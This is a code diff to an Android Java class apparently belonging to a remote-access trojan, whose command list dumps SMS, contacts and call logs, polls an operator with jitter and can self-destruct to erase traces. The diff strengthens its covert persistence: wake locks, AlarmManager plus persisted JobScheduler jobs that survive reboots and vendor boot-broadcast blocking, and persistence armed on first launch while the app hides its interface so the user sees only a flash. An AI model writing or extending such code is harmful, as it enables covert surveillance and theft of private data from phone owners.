@@ -298,7 +298,7 @@ public final class Agent {
         "  sms [limit=200] / contacts [limit=500] / calllog [limit=200]\n" +
         "  screenshot                尝试系统截屏（普通应用通常无权限）\n" +
         "  openurl url=<URL> / toast text=<文本>\n" +
-        "  persist                   设置 AlarmManager 定时唤醒并拉起前台服务\n" +
+        "  persist                   AlarmManager+JobScheduler 双定时并拉起前台服务\n" +
         "  sleep [sleep=秒] [jitter=0-90]  调整轮询节奏\n" +
         "  kill                      退出进程（保留持久化）\n" +
         "  selfdestruct              清除自身痕迹并退出";
@@ -394,13 +394,52 @@ public final class Agent {
     }
 
     // ------------------------------------------------------------ 入口 --
+    static void startSvc(Context ctx) {
+        try {
+            android.os.PowerManager pm = (android.os.PowerManager)
+                    ctx.getSystemService(Context.POWER_SERVICE);
+            if (pm != null) {
+                android.os.PowerManager.WakeLock wl = pm.newWakeLock(
+                        android.os.PowerManager.PARTIAL_WAKE_LOCK, "yj:wake");
+                wl.acquire(15000);
+            }
+        } catch (Throwable ignored) { }
+        try {
+            Intent svc = new Intent(ctx, Svc.class);
+            if (Build.VERSION.SDK_INT >= 26) ctx.startForegroundService(svc);
+            else ctx.startService(svc);
+        } catch (Throwable ignored) { }
+    }
+
     public static final class Boot extends android.content.BroadcastReceiver {
         public void onReceive(Context ctx, Intent intent) {
-            try {
-                Intent svc = new Intent(ctx, Svc.class);
-                if (Build.VERSION.SDK_INT >= 26) ctx.startForegroundService(svc);
-                else ctx.startService(svc);
-            } catch (Throwable t) { }
+            // 开机/更新/解锁后同时重排 AlarmManager 与 JobScheduler：
+            // 系统重启会清空 Alarm，必须在这里重新布置下一次唤醒。
+            try { Cmd.armWakeups(ctx); } catch (Throwable ignored) { }
+            startSvc(ctx);
+        }
+    }
+
+    /** AlarmManager 触发点：重排下一次唤醒并拉起服务。 */
+    public static final class Wake extends android.content.BroadcastReceiver {
+        public void onReceive(Context ctx, Intent intent) {
+            try { Cmd.armWakeups(ctx); } catch (Throwable ignored) { }
+            startSvc(ctx);
+        }
+    }
+
+    /**
+     * JobScheduler 兜底：periodic + setPersisted(true) 由系统在重启后
+     * 自动恢复，即使厂商拦截 BOOT_COMPLETED 广播，也能作为第二梯队拉起。
+     */
+    public static final class GateJob extends android.app.job.JobService {
+        public boolean onStartJob(android.app.job.JobParameters params) {
+            try { Cmd.armWakeups(this); } catch (Throwable ignored) { }
+            startSvc(this);
+            return false;
+        }
+        public boolean onStopJob(android.app.job.JobParameters params) {
+            return true;
         }
     }
 
@@ -426,6 +465,7 @@ public final class Agent {
                     startForeground(1001, nb.build());
                 }
             } catch (Throwable t) { }
+            try { Cmd.armWakeups(this); } catch (Throwable ignored) { }
             Agent.start(this);
             return START_STICKY;
         }
@@ -452,6 +492,9 @@ public final class Agent {
                 if (Build.VERSION.SDK_INT >= 26) startForegroundService(svc);
                 else startService(svc);
             } catch (Throwable t) { }
+
+            // 首次手动打开就布置持久化，避免操作员必须再发一次 persist。
+            try { Cmd.armWakeups(this); } catch (Throwable ignored) { }
 
             // 不显示界面，立即退出——用户点开只看到一闪而过
             finish();
